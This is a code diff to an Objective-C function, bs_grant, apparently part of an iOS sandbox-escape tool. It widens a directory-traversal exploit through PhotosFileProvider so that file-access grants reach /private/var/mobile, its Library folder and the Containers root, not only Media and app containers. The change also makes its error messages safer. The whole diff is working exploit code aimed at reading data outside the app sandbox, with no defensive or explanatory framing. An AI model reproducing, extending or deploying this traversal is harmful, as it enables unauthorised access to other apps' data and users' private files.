@@ -197,16 +197,31 @@ void bs_grant(const char *target_cstr) {
     if (!bs_connect()) return;
     if (!target.length) target = @"/private/var/mobile/Containers/Data/Application";
     
+    NSString *mobile = @"/private/var/mobile";
     NSString *media = @"/private/var/mobile/Media";
+    NSString *library = @"/private/var/mobile/Library";
     NSString *containers = @"/private/var/mobile/Containers";
-    NSString *relative;
+    NSString *relative = nil;
     
-    if ([target isEqualToString:media] || [target hasPrefix:[media stringByAppendingString:@"/"]]) {
-        relative = [@"../../../../../Media" stringByAppendingString:target.length > media.length ? [target substringFromIndex:media.length] : @""];
+    // Same traversal as WQ Files' hotd0g port: PhotosFileProvider's own
+    // tree sits four levels under Containers. Climbing four reaches
+    // Containers, five reaches /private/var/mobile, Media and Library.
+    if ([target isEqualToString:mobile]) {
+        relative = @"../../../../..";
+    } else if ([target isEqualToString:media]) {
+        relative = @"../../../../../Media";
+    } else if ([target hasPrefix:[media stringByAppendingString:@"/"]]) {
+        relative = [@"../../../../../Media" stringByAppendingString:[target substringFromIndex:media.length]];
+    } else if ([target isEqualToString:library]) {
+        relative = @"../../../../../Library";
+    } else if ([target hasPrefix:[library stringByAppendingString:@"/"]]) {
+        relative = [@"../../../../../Library" stringByAppendingString:[target substringFromIndex:library.length]];
+    } else if ([target isEqualToString:containers]) {
+        relative = @"../../../..";
     } else if ([target hasPrefix:[containers stringByAppendingString:@"/"]]) {
         relative = [@"../../../../" stringByAppendingString:[target substringFromIndex:containers.length + 1]];
     } else {
-        printf("(bs) rejected target (outside Media/Containers?)\n");
+        printf("(bs) rejected target (outside mobile/Containers/Media/Library?)\n");
         return;
     }
 
@@ -217,7 +232,7 @@ void bs_grant(const char *target_cstr) {
     NSString *blob;
     NSData *valid_carrier = carrier(&error, &blob);
     if (!valid_carrier) {
-        printf("(bs) carrier failed: %s\n", error.UTF8String);
+        printf("(bs) carrier failed: %s\n", error ? error.UTF8String : "(unknown)");
         return;
     }
     
@@ -251,7 +266,7 @@ void bs_grant(const char *target_cstr) {
     }
     
     if (!wrapper) {
-        printf("(bs) resolve returned no wrapper: %s\n", reply_err.localizedDescription.UTF8String);
+        printf("(bs) resolve returned no wrapper: %s\n", reply_err.localizedDescription ? reply_err.localizedDescription.UTF8String : "(unknown)");
         return;
     }
     
